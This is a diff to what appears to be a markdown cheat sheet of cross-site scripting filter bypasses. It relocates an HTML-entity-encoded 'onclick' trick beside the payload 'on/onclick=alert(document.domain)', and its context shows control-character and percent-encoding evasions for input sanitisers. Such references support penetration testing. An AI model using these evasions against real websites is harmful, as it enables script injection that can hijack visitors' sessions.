@@ -24,7 +24,10 @@ The one that worked in that application was:
 ```
 on/onclick=alert(document.domain)
 ```
-
+Try encoding onclick as
+```
+%26%23X6f%26%23X6e%26%23X63%26%23X6c%26%23X69%26%23X63%26%23X6b
+```
 ## Able to inject script, iframe, anchor but something is parsing your input?
 %0A,%1A,%0B,%1B,%0C,%1C,%0D,%1D,%0E,%1E,%0F,%1F may be able to help you
 ```html
@@ -191,14 +194,6 @@ A lot of times you will notice that " or ' has become %22 or %27 in Chrome, Fire
 \x27 -- '
 %26lt; or %26lt -- <
 %26gt; or %26gt -- >
-```
-Event Removal by name
-```
-onclick
-```
-Try encoding as
-```
-%26%23X6f%26%23X6e%26%23X63%26%23X6c%26%23X69%26%23X63%26%23X6b
 ```
 Html Tags Blocked as a payload could be (adjustment might need to be made if it blocks = ( ) or even modify the %3C and %3E)
 ```
